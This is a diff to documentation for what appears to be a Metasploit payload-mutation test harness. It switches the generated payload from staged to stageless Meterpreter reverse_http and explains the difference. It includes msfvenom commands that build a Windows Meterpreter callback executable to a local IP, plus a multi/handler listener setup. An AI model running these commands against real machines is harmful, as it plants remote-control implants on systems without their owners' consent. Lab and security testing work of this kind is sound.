@@ -8,7 +8,7 @@ Tested against metasploit-framework `6.5.16-dev-6b9b599a52` with Ruby 3.4.13
 MutaGen-ICE runs the candidate worktree's own `msfvenom` directly:
 
 ```text
-<ruby> <worktree>/msfvenom -p windows/x64/meterpreter/reverse_http \
+<ruby> <worktree>/msfvenom -p windows/x64/meterpreter_reverse_http \
   LHOST=192.168.88.13 LPORT=8888 -f exe -o <worktree>/tmp/msf_http_8888.exe
 ```
 
@@ -20,13 +20,18 @@ is involved for the shared framework payload; the native Meterpreter binaries
 come from the `metasploit-payloads` gem, with overrides searched first in
 `~/.msf4/payloads/meterpreter/` and the framework's `data/meterpreter/`.
 
-For the staged payload `windows/x64/meterpreter/reverse_http`, the generated
-exe is only the HTTP stager (~7.7 KB PE, ~700-900 bytes payload). When it runs,
-it phones home to the handler, which responds with the Meterpreter stage DLL
-from the *handler's* framework. Use the stageless
-`windows/x64/meterpreter_reverse_http` payload (or update the handler's
-`data/meterpreter` binaries) if candidate edits to the stage/loader need to be
-served by an unmodified running handler.
+The config uses the stageless payload `windows/x64/meterpreter_reverse_http`
+(~276 KB PE, ~270 KB payload). It embeds the Meterpreter stage, reflective
+loader, and transport configuration directly in the generated executable, so
+candidate worktree changes to the stage/loader generation and candidate-local
+`data/meterpreter` overrides are baked into the exe and no stage download is
+needed from the handler. The running handler must use the matching stageless
+payload name, `windows/x64/meterpreter_reverse_http`.
+
+For comparison, the staged payload `windows/x64/meterpreter/reverse_http`
+generates only the HTTP stager (~7.7 KB PE, ~700-900 bytes payload); it phones
+home to the handler, which serves the Meterpreter stage DLL from the handler
+framework's `metasploit-payloads` binaries.
 
 ## Callback detection: msgrpc MessagePack RPC
 
@@ -76,12 +81,12 @@ which defaults to HTTPS on port 55553). The config explicitly sets
 In `~/repos/metasploit-framework`:
 
 ```text
-./msfvenom -p windows/x64/meterpreter/reverse_http \
+./msfvenom -p windows/x64/meterpreter_reverse_http \
   LHOST=192.168.88.13 LPORT=8888 -f exe -o tmp/msf_http_8888.exe
 
 ./msfconsole -q
 use exploit/multi/handler
-set PAYLOAD windows/x64/meterpreter/reverse_http
+set PAYLOAD windows/x64/meterpreter_reverse_http
 set LHOST 0.0.0.0
 set LPORT 8888
 set ExitOnSession false
